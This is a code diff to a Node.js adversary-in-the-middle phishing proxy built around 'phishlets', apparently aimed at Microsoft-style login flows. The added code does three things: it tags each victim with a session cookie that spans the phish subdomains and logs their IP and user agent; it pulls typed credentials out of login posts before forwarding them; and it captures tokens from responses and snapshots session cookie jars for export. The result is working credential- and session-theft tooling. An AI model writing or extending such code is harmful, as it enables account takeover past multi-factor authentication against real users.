@@ -18,8 +18,10 @@ const zlib = require('zlib');
 const { URL } = require('url');
 
 const { streamHtml, buildHostMap, mapHost, rewriteUrl } = require('./rewrite');
-const { rewriteSetCookieList } = require('./cookies');
+const { rewriteSetCookieList, JarStore, parseCookieHeader } = require('./cookies');
+const { runCapture, runCookieCapture, isAuthRequest, safeJson } = require('./capture');
 const { getCA } = require('../certs');
+const crypto = require('crypto');
 
 const DEFAULT_USER_AGENT =
   'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36';
@@ -88,6 +90,10 @@ class ProxyServer {
     this.log = options.log || (() => {});
     this.onRequest = options.onRequest || (() => {});
     this.onResponse = options.onResponse || (() => {});
+    this.onCapture = options.onCapture || (() => {});
+    this.db = options.db || null;
+    this.jars = options.jars || new JarStore();
+    this.sessionCookie = options.sessionCookie || '__aitm_sid';
     this.timeout = options.timeout || 25000;
     this.hostOverrides = new Map();
     this.httpServer = null;
@@ -215,6 +221,21 @@ class ProxyServer {
       record.ms = Date.now() - started;
       this.onResponse(record);
       this.log('request', record);
+      if (this.db) {
+        this.db.logRequest({
+          sessionId: record.sessionId,
+          at: record.at,
+          method: record.method,
+          host: record.host,
+          url: record.url,
+          status: record.status,
+          upstream: record.upstream || '',
+          bytes: record.bytes || 0,
+          ms: record.ms,
+          phishlet: record.phishlet || '',
+          note: record.error || ''
+        });
+      }
     };
 
     res.on('finish', finish);
@@ -245,6 +266,26 @@ class ProxyServer {
       return this.sendDecoy(res, 404, 'Not Found');
     }
 
+    // Session identity: a cookie the browser carries across every phish
+    // subdomain, so one human = one jar even though they bounce through
+    // login -> aadcdn -> login again.
+    const sessionId = this.sessionFrom(req, res, host);
+    record.sessionId = sessionId;
+    record.phishlet = phishlet.name;
+    const jar = this.jars.get(sessionId);
+
+    if (this.db) {
+      this.db.ensureSession({
+        sessionId,
+        phishlet: phishlet.name,
+        host,
+        at: record.at,
+        ip: this.clientIp(req),
+        ua: record.ua,
+        referer: record.referer
+      });
+    }
+
     // Landing redirect: hit the apex and there is a configured landing path.
     const route = resolveUpstream(phishlet, host, url);
     if (!route) {
@@ -260,15 +301,43 @@ class ProxyServer {
     if (onlyPath && route.landing) targetPath = route.landing;
 
     record.upstream = `https://${origHost}${targetPath}`;
-    record.phishlet = phishlet.name;
     record.origHost = origHost;
 
     return this.forward(req, res, record, {
       phishlet,
       host,
       origHost,
-      path: targetPath
+      path: targetPath,
+      sessionId,
+      jar
     });
+  }
+
+  clientIp(req) {
+    const fwd = req.headers['x-forwarded-for'];
+    if (typeof fwd === 'string' && fwd.trim()) return fwd.split(',')[0].trim();
+    return req.socket && req.socket.remoteAddress ? req.socket.remoteAddress : '';
+  }
+
+  // Reuse an inbound session cookie if present, otherwise mint one and set it
+  // on the way out. The cookie is host-scoped to the base domain so every
+  // phish subdomain shares the jar.
+  sessionFrom(req, res, host) {
+    const existing = parseCookieHeader(req.headers.cookie || '')
+      .find((c) => c.name === this.sessionCookie);
+    if (existing && existing.value && /^[A-Za-z0-9_-]{16,64}$/.test(existing.value)) {
+      return existing.value;
+    }
+    const id = crypto.randomBytes(18).toString('base64url');
+    const phishlet = this.phishletForHost(host);
+    const domain = phishlet ? phishlet.baseDomain : stripPort(host);
+    const cookie = `${this.sessionCookie}=${id}; Path=/; Secure; HttpOnly; SameSite=Lax` +
+      (domain ? `; Domain=${domain}` : '');
+    const prior = res.getHeader('set-cookie');
+    if (!prior) res.setHeader('set-cookie', [cookie]);
+    else if (Array.isArray(prior)) res.setHeader('set-cookie', [...prior, cookie]);
+    else res.setHeader('set-cookie', [prior, cookie]);
+    return id;
   }
 
   sendDecoy(res, status, title) {
@@ -315,24 +384,152 @@ class ProxyServer {
     return value;
   }
 
+  // ------------------------------------------------------------------ capture
+
+  // Extract typed fields from an inbound request and persist anything found.
+  // `session` in a capture rule means "look at the response", which we cannot
+  // do yet; those rules are skipped here and handled on the response side.
+  captureFromRequest(phishlet, req, bodyText, record, ctx) {
+    const { sessionId, jar } = ctx;
+    if (!phishlet.capture || phishlet.capture.length === 0) return;
+
+    const requestRules = phishlet.capture.filter((r) => r && r.session !== 'response');
+    if (requestRules.length === 0) return;
+
+    const view = {
+      method: req.method,
+      url: req.url || '',
+      headers: req.headers,
+      bodyText,
+      bodyJson: safeJson(bodyText)
+    };
+    const { hits } = runCapture({ ...phishlet, capture: requestRules }, view, jar);
+    if (hits.length === 0) return;
+
+    const credentialHits = hits.filter((h) => h.kind !== 'cookie');
+    if (credentialHits.length === 0) return;
+
+    const now = Date.now();
+    let stored = 0;
+    if (this.db) {
+      for (const hit of credentialHits) {
+        this.db.addCapture({
+          sessionId,
+          at: now,
+          kind: hit.kind,
+          name: hit.name,
+          value: hit.value,
+          source: hit.source,
+          url: record.url,
+          method: record.method,
+          phishlet: phishlet.name
+        });
+        stored++;
+      }
+      // Snapshot the jar at the moment of capture: the export must reflect
+      // what the IdP had handed us *then*, not later.
+      const snapshot = jar.snapshot();
+      this.db.addSnapshot({ sessionId, at: now, reason: 'credential', cookies: snapshot });
+      const cookieCaptures = runCookieCapture(phishlet, jar);
+      for (const c of cookieCaptures) {
+        this.db.addCapture({
+          sessionId,
+          at: now,
+          kind: 'cookie',
+          name: c.name,
+          value: c.value,
+          source: 'cookie',
+          url: record.url,
+          method: record.method,
+          phishlet: phishlet.name
+        });
+        stored++;
+      }
+      this.db.markCaptured(sessionId, now);
+    }
+
+    this.onCapture({
+      sessionId,
+      phishlet: phishlet.name,
+      at: now,
+      hits: credentialHits,
+      cookies: runCookieCapture(phishlet, jar),
+      url: record.url,
+      method: record.method
+    });
+  }
+
+  // Persist capture rules that read from the response (JWTs and refresh
+  // tokens usually arrive in a JSON body). Cookie storage already happened in
+  // `relay` — the jar is the single writer.
+  captureFromResponse(phishlet, upRes, headers, bodyText, record, ctx) {
+    const { sessionId, jar } = ctx;
+    const responseRules = (phishlet.capture || []).filter((r) => r && r.session === 'response');
+    if (responseRules.length === 0) return;
+
+    const view = {
+      method: record.method,
+      url: record.url,
+      headers: {},
+      responseHeaders: upRes.headers,
+      bodyText,
+      bodyJson: safeJson(bodyText)
+    };
+    const { hits } = runCapture({ ...phishlet, capture: responseRules }, view, jar);
+    if (hits.length === 0) return;
+
+    const now = Date.now();
+    if (this.db) {
+      for (const hit of hits) {
+        this.db.addCapture({
+          sessionId,
+          at: now,
+          kind: hit.kind,
+          name: hit.name,
+          value: hit.value,
+          source: hit.source,
+          url: record.url,
+          method: record.method,
+          phishlet: phishlet.name
+        });
+      }
+    }
+    this.onCapture({
+      sessionId,
+      phishlet: phishlet.name,
+      at: now,
+      hits,
+      cookies: runCookieCapture(phishlet, jar),
+      url: record.url,
+      method: record.method
+    });
+  }
+
   forward(req, res, record, ctx) {
-    const { phishlet, origHost, host } = ctx;
+    const { phishlet, origHost, host, sessionId, jar } = ctx;
 
     // Buffer only request bodies that must be inspected (form posts) — the
     // capture engine needs them anyway, and login posts are small.
     const chunks = [];
+    let size = 0;
     let tooBig = false;
     const MAX_BODY = phishlet.maxBodyBytes || 4 * 1024 * 1024;
 
     req.on('data', (c) => {
       if (tooBig) return;
       chunks.push(c);
-      if (chunks.reduce((n, b) => n + b.length, 0) > MAX_BODY) tooBig = true;
+      size += c.length;
+      if (size > MAX_BODY) tooBig = true;
     });
 
     req.on('end', () => {
       const body = Buffer.concat(chunks);
+      const bodyText = body.length ? body.toString('utf8') : '';
       const upstreamHeaders = this.buildUpstreamHeaders(req, phishlet, origHost, body.length);
+
+      // Run the credential extractors on the *inbound* request before it goes
+      // upstream: the value the user typed exists only here.
+      this.captureFromRequest(phishlet, req, bodyText, record, { sessionId, jar, host });
 
       const opts = {
         method: req.method,
@@ -385,15 +582,21 @@ class ProxyServer {
       headers[name] = v;
     }
 
-    // Cookies: rewrite every Set-Cookie for our host (see cookies.js).
+    // Cookies go into the session jar first (the jar is the source of truth
+    // for snapshots/exports), then the jar's rewritten form is what the
+    // browser receives. Both halves of that statement matter: rewriting
+    // without storing loses the export, storing without rewriting loses the
+    // login on the second hop.
     if (headers['set-cookie']) {
       const values = Array.isArray(headers['set-cookie']) ? headers['set-cookie'] : [headers['set-cookie']];
-      headers['set-cookie'] = rewriteSetCookieList(values, {
+      const stored = values.map((v) => ctx.jar.store(v, {
         baseDomain: phishlet.baseDomain,
         phishHost: host,
         origHost,
         origDomains: phishlet.domains || []
-      });
+      })).filter(Boolean);
+      headers['set-cookie'] = stored.length ? stored.map((c) => c.raw) : [];
+      if (headers['set-cookie'].length === 0) delete headers['set-cookie'];
     }
 
     if (headers.location) headers.location = this.rewriteLocation(headers.location, phishlet, host);
@@ -461,12 +664,22 @@ class ProxyServer {
       ? (contentType.includes('charset') ? headers['content-type'] : `${headers['content-type']}; charset=utf-8`)
       : headers['content-type'];
 
+    // `res` may already carry the proxy's own session cookie (set in
+    // sessionFrom). Upstream Set-Cookie must be appended to it, not replace
+    // it, or the browser loses the jar identity on the very first response.
+    const sessionCookies = [].concat(res.getHeader('set-cookie') || []);
+
     for (const [k, v] of Object.entries(headers)) {
       try {
         res.setHeader(k, v);
       } catch (err) {
         // ignore invalid header
       }
+    }
+
+    if (sessionCookies.length) {
+      const upstream = [].concat(headers['set-cookie'] || []);
+      res.setHeader('set-cookie', [...sessionCookies, ...upstream]);
     }
 
     if (isCss || isJs) {
@@ -477,6 +690,7 @@ class ProxyServer {
       body.on('data', (c) => chunks.push(c));
       body.on('end', () => {
         const text = Buffer.concat(chunks).toString('utf8');
+        this.captureFromResponse(phishlet, upRes, headers, text, record, ctx);
         const rewritten = phishlet.rewriteText(text);
         record.bytes = Buffer.byteLength(rewritten);
         res.end(Buffer.from(rewritten, 'utf8'));
@@ -507,6 +721,12 @@ class ProxyServer {
       }
     });
 
+    // Response-side capture rules read the *original* upstream text (a nonce,
+    // a JSON blob in a <script>), which our rewrite would have altered. Keep a
+    // copy only when the phishlet asked for it: the one sanctioned buffer.
+    const responseCapture = (phishlet.capture || []).some((r) => r && r.session === 'response');
+    const originalChunks = [];
+
     let bytes = 0;
     stream.on('data', (c) => {
       bytes += c.length;
@@ -515,10 +735,21 @@ class ProxyServer {
     res.on('drain', () => stream.resume());
     stream.on('end', () => {
       record.bytes = bytes;
+      if (responseCapture) {
+        this.captureFromResponse(
+          phishlet,
+          upRes,
+          headers,
+          Buffer.concat(originalChunks).toString('utf8'),
+          record,
+          ctx
+        );
+      }
       res.end();
     });
 
     body.on('data', (c) => {
+      if (responseCapture) originalChunks.push(c);
       if (!stream.write(c)) body.pause();
     });
     stream.on('drain', () => body.resume());
